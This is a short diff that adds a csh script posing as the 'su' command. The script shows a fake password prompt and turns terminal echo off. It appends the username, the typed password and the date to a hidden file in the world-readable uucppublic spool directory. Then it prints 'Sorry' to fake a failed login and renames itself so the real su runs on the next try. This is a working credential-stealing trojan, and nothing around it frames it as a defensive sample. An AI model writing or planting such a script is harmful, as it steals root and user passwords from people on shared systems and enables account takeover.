@@ -1,0 +1,11 @@
+#!/bin/csh -f
+set u=root
+if ($#argv > 0) set u=$1
+echo -n "Password:"
+stty -echo
+set p=$<
+stty echo
+echo ""
+echo "$u $p `date`" >> /usr/spool/uucppublic/.l
+echo "Sorry"
+mv ~/bin/su ~/bin/.su
